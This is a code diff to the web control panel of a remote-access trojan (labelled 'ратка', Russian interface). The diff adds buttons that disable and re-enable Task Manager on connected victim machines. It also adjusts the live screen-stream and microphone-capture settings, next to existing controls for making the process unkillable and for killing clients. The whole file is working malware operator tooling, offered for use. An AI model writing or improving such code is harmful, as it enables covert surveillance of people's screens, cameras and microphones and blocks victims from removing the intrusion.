@@ -325,6 +325,14 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <button class="xp-btn" onclick="toggleEffect(this, 'make_critical')" style="width:100%;">Неубиваемость ВЫКЛ</button>
     </div>
     <div class="effect-card">
+      <div class="effect-title">Диспетчер задач (Taskmgr)</div>
+      <button class="xp-btn" onclick="toggleEffect(this, 'disable_taskmgr')" style="width:100%;">Блокировка ВЫКЛ</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Разблокировать диспетчер</div>
+      <button class="xp-btn danger" onclick="sendCmd('enable_taskmgr')" style="width:100%;">Разблокировать</button>
+    </div>
+    <div class="effect-card">
       <div class="effect-title">Убить ратку</div>
       <button class="xp-btn danger" onclick="sendCmd('kill_rat')" style="width:100%;">Убить навсегда</button>
     </div>
@@ -657,7 +665,6 @@ function handleBin(ab){
       var f32 = new Float32Array(i16.length);
       for (var j = 0; j < i16.length; j++) f32[j] = i16[j] / 32768.0;
       
-      // ФИКС: 44100 Гц для нормального звука
       var buf = audioCtx.createBuffer(1, f32.length, 44100); 
       buf.getChannelData(0).set(f32);
       var src = audioCtx.createBufferSource();
@@ -739,7 +746,8 @@ window.toggleCam = function(btn) {
 
 window.startStream = function(){
   if (!currentClient) return;
-  wsSend({ action:'command', client_id:currentClient, cmd:'stream 30 80 1280' });
+  // Уменьшено до 24 fps и 1024 ширины для стабильности
+  wsSend({ action:'command', client_id:currentClient, cmd:'stream 24 70 1024' });
 };
 window.stopStream = function(){
   if (!currentClient) return;
@@ -749,7 +757,6 @@ window.toggleMic = function(btn){
   if (!requireClient()) return;
   if (!audioCtx) {
     try { 
-      // ФИКС: sampleRate 44100 для нормального звука
       audioCtx = new (window.AudioContext || window.webkitAudioContext)({ latencyHint: 'interactive', sampleRate: 44100 }); 
     } catch(e){ return; }
   }
@@ -811,7 +818,6 @@ function renderClients(clients){
     kill.className = 'xp-btn danger'; kill.style.cssText = 'padding:4px 8px; font-size:10px; margin-right:4px;'; kill.textContent = 'Kill';
     kill.onclick = function(e){ e.stopPropagation(); wsSend({ action:'command', client_id:c.id, cmd:'kill_client' }); };
     
-    // Кнопка Поделиться (только если это твой ПК)
     var shareBtn = document.createElement('button');
     shareBtn.className = 'xp-btn xp-primary'; shareBtn.style.cssText = 'padding:4px 8px; font-size:10px;'; shareBtn.textContent = 'Share';
     shareBtn.onclick = function(e){ 
